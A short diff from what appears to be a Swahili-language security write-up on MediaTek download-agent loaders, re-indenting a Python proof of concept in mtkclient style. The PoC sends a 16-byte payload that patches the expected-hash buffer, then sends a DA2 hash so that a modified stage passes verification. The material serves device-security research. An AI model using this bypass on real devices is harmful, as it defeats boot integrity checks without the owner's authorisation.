@@ -23,13 +23,13 @@ Kwenye loaders zilizoathirika, address na size zisizokaguliwa zinaweza kumpa att
 ## Muundo mdogo wa PoC (mtindo wa mtkclient)
 ```python
 if self.xsend(self.Cmd.BOOT_TO):
-payload = bytes.fromhex("a4de2200000000002000000000000000")
-if self.xsend(payload) and self.status() == 0:
-import hashlib
-da_hash = hashlib.sha256(self.daconfig.da2).digest()
-if self.xsend(da_hash):
-self.status()
-self.info("All good!")
+    payload = bytes.fromhex("a4de2200000000002000000000000000")
+    if self.xsend(payload) and self.status() == 0:
+        import hashlib
+        da_hash = hashlib.sha256(self.daconfig.da2).digest()
+        if self.xsend(da_hash):
+            self.status()
+            self.info("All good!")
 ```
 - `payload` ya baiti 16 inazalisha tena blob iliyozingatiwa katika workflow ya paid-tool na kutumiwa na implementation iliyochapishwa ku-patch buffer ya expected-hash. Ni loader-specific, si patch ya hash-slot inayoweza kutumika kwenye kila SoC au DA.<sup>[[1]](#references)[[2]](#references)</sup>
 - `sha256(...).digest()` hutuma raw bytes (si hex), ili DA1 ilinganishe na buffer iliyopatchiwa.
